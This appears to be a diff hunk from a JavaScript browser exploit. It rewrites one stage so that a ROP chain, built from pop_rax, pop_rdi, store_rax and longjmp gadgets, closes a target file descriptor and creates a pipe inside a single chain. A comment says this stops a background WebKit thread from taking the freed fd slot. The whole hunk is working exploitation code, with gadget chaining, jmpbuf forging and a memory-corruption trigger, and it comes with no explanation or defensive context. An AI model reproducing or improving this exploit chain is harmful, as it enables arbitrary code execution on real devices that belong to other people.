@@ -9086,14 +9086,28 @@ if (p12fdTgtOff + 0x18 > 0x1000) {
   p12fdTgtFd = p12fdHitFd - 1;
 }
 if (p12fdTgtOff < 0 || p12fdTgtFd < 0) { if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; } verdict('P12FD_TGTFAIL', 'fail'); return; }
-p12_frame(6, p12fdTgtFd, 0, 0, 0, 0, 0);
-seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
-triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-const p12fdClsL = stage_view.getUint32(RESULT_OFF, true), p12fdClsH = stage_view.getUint32(RESULT_OFF + 4, true);
+// Close tgtFd and create the pipe in one ROP chain so a background WebKit
+// thread cannot steal the freed fd slot between the two syscalls.
 stage_write64(stage_view, p12fdPipeFdsOff, 0);
-p12_frame(687, stage.backing + p12fdPipeFdsOff, 0, 0, 0, 0, 0);
+stage_write64(stage_view, p12fdPipeFdsOff + 8, 0);
+let p12fdCpPos = P12FD_CHAIN;
+const p12fdPushCp = (v) => { stage_write64(stage_view, p12fdCpPos, v); p12fdCpPos += 8; };
+p12fdPushCp(targets.pop_rax); p12fdPushCp(6);
+p12fdPushCp(targets.pop_rdi); p12fdPushCp(p12fdTgtFd);
+p12fdPushCp(trampoline);
+p12fdPushCp(targets.pop_rdi); p12fdPushCp(stage.backing + p12fdPipeFdsOff + 0x10);
+p12fdPushCp(targets.store_rax);
+p12fdPushCp(targets.pop_rax); p12fdPushCp(687);
+p12fdPushCp(targets.pop_rdi); p12fdPushCp(stage.backing + p12fdPipeFdsOff);
+p12fdPushCp(trampoline);
+p12fdPushCp(targets.pop_rdi); p12fdPushCp(stage.backing + RESULT_OFF);
+p12fdPushCp(targets.store_rax);
+p12fdPushCp(targets.pop_rdi); p12fdPushCp(stage.backing + JMPBUF_ORIG);
+p12fdPushCp(targets.ret); p12fdPushCp(targets.longjmp_fn);
 seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
 triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+const p12fdClsL = stage_view.getUint32(p12fdPipeFdsOff + 0x10, true), p12fdClsH = stage_view.getUint32(p12fdPipeFdsOff + 0x14, true);
 const p12fdP2L = stage_view.getUint32(RESULT_OFF, true), p12fdP2H = stage_view.getUint32(RESULT_OFF + 4, true);
 const p12fdPRfd = stage_view.getInt32(p12fdPipeFdsOff, true);
 const p12fdPWfd = stage_view.getInt32(p12fdPipeFdsOff + 4, true);
